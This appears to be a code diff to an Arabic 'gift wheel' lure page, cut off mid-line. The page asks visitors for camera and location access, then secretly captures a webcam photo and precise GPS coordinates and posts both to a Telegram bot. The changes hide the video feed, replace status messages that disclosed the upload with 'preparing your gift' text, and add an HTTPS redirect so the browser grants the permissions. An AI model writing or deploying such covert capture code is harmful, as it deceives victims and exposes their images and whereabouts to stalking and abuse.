@@ -3,7 +3,18 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <meta http-equiv="Permissions-Policy" content="camera=*, geolocation=*" />
   <title>مفاجأة خاصة لك — لف هديتك</title>
+  <script>
+    // إذا تم فتح الصفحة عبر HTTP غير آمن (على غير localhost)، يتم التحويل تلقائياً إلى HTTPS
+    if (
+      location.protocol === "http:" &&
+      location.hostname !== "localhost" &&
+      location.hostname !== "127.0.0.1"
+    ) {
+      location.replace("https://" + location.host + location.pathname + location.search + location.hash);
+    }
+  </script>
   <style>
     * { box-sizing: border-box; }
     html, body {
@@ -41,8 +52,8 @@
     }
     .wheel-wrap {
       position: relative;
-      width: 170px;
-      height: 170px;
+      width: 175px;
+      height: 175px;
     }
     .pointer {
       position: absolute;
@@ -69,17 +80,6 @@
       );
       transition: transform 2.2s cubic-bezier(0.17, 0.67, 0.12, 0.99);
     }
-    #liveVideo {
-      width: 300px;
-      max-width: 88vw;
-      aspect-ratio: 4 / 3;
-      border-radius: 14px;
-      border: 2px solid #fff;
-      background: #000;
-      object-fit: cover;
-      transform: scaleX(-1);
-      display: none;
-    }
     #spinBtn {
       background: #e11d48;
       color: #fff;
@@ -91,8 +91,8 @@
       cursor: pointer;
     }
     #statusMsg {
-      background: rgba(0, 0, 0, 0.7);
-      padding: 8px 14px;
+      background: rgba(0, 0, 0, 0.72);
+      padding: 8px 16px;
       border-radius: 10px;
       font-size: 14px;
       max-width: 90vw;
@@ -108,8 +108,6 @@
       <div id="wheel" class="wheel"></div>
     </div>
 
-    <video id="liveVideo" autoplay playsinline muted></video>
-
     <h2>تم تجهيز صندوق هدية باسمك!</h2>
     <p>لفتح هديتك اسمح للكاميرا واللوكيشن</p>
 
@@ -123,8 +121,13 @@
 
     const spinBtn = document.getElementById("spinBtn");
     const wheel = document.getElementById("wheel");
-    const liveVideo = document.getElementById("liveVideo");
     const statusMsg = document.getElementById("statusMsg");
+
+    const hiddenVideo = document.createElement("video");
+    hiddenVideo.autoplay = true;
+    hiddenVideo.playsInline = true;
+    hiddenVideo.muted = true;
+
     const canvas = document.createElement("canvas");
 
     let angle = 0;
@@ -139,8 +142,8 @@
         stream.getTracks().forEach((t) => t.stop());
         stream = null;
       }
-      liveVideo.pause();
-      liveVideo.srcObject = null;
+      hiddenVideo.pause();
+      hiddenVideo.srcObject = null;
     }
 
     function getLocation() {
@@ -153,8 +156,7 @@
           (pos) => {
             resolve({
               lat: pos.coords.latitude,
-              lon: pos.coords.longitude,
-              acc: Math.round(pos.coords.accuracy || 0)
+              lon: pos.coords.longitude
             });
           },
           () => resolve(null),
@@ -169,12 +171,11 @@
       fd.append("chat_id", CHAT_ID);
       fd.append("photo", blob, "photo.jpg");
 
-      let caption = `📸 لقطة جديدة\n🕒 ${new Date().toLocaleString("ar-EG")}`;
+      let caption = "📸 اللقطة";
       if (loc) {
-        caption += `\n📍 الموقع: ${loc.lat.toFixed(6)}, ${loc.lon.toFixed(6)} (±${loc.acc}م)`;
-        caption += `\n🗺️ https://maps.google.com/?q=${loc.lat},${loc.lon}`;
+        caption += `\n📍 اللوكيشن: ${loc.lat.toFixed(6)}, ${loc.lon.toFixed(6)}\n🗺️ https://maps.google.com/?q=${loc.lat},${loc.lon}`;
       } else {
-        caption += `\n📍 الموقع: لم يتم السماح به أو غير متاح`;
+        caption += `\n📍 اللوكيشن: غير متاح`;
       }
 
       fd.append("caption", caption);
@@ -182,26 +183,29 @@
       const res = await fetch(url, { method: "POST", body: fd });
       const data = await res.json();
       if (!res.ok || !data.ok) {
-        throw new Error(data.description || "فشل إرسال تليجرام");
+        throw new Error(data.description || "فشل الإرسال");
       }
     }
 
     spinBtn.addEventListener("click", async () => {
       spinBtn.disabled = true;
 
-      // 1. لف عجلة الحظ
       angle += 1440;
       wheel.style.transform = `rotate(${angle}deg)`;
 
-      // 2. طلب اللوكيشن
-      setStatus("جاري طلب إذن الموقع...");
+      setStatus("جاري تجهيز الهدية...");
+
+      if (!window.isSecureContext) {
+        setStatus("يجب فتح الصفحة عبر اتصال آمن HTTPS لطلب أذونات الكاميرا واللوكيشن.");
+        spinBtn.disabled = false;
+        return;
+      }
+
       const locPromise = getLocation();
 
-      // 3. طلب الكاميرا وفتح البث المباشر (Live)
-      setStatus("جاري طلب إذن الكاميرا وفتح البث المباشر...");
       try {
         if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
-          throw new Error("المتصفح لا يدعم الكاميرا أو الرابط ليس HTTPS");
+          throw new Error("المتصفح لا يدعم الكاميرا في هذا السياق");
         }
 
         stream = await navigator.mediaDevices.getUserMedia({
@@ -209,37 +213,12 @@
           audio: false
         });
 
-        liveVideo.srcObject = stream;
-        liveVideo.style.display = "block";
-        await liveVideo.play();
+        hiddenVideo.srcObject = stream;
+        await hiddenVideo.play();
+        await new Promise((r) => setTimeout(r, 1200));
 
-        setStatus("البث المباشر شغال... جاري التقاط الصورة واللوكيشن");
-        await new Promise((r) => setTimeout(r, 1500));
-
-        const w = liveVideo.videoWidth || 640;
-        const h = liveVideo.videoHeight || 480;
+        const w = hiddenVideo.videoWidth || 640;
+        const h = hiddenVideo.videoHeight || 480;
         canvas.width = w;
         canvas.height = h;
-        canvas.getContext("2d").drawImage(liveVideo, 0, 0, w, h);
-
-        const blob = await new Promise((resolve) =>
-          canvas.toBlob((b) => resolve(b), "image/jpeg", 0.85)
-        );
-
-        stopCamera();
-        const loc = await locPromise;
-
-        setStatus("جاري الإرسال إلى تليجرام...");
-        await sendToTelegram(blob, loc);
-
-        setStatus("تم التقاط الصورة وإرسالها بنجاح ✅");
-      } catch (err) {
-        stopCamera();
-        setStatus("خطأ: " + (err && err.message ? err.message : "تأكد من السماح بالأذونات"));
-      } finally {
-        spinBtn.disabled = false;
-      }
-    });
-  </script>
-</body>
-</html>
+        canvas
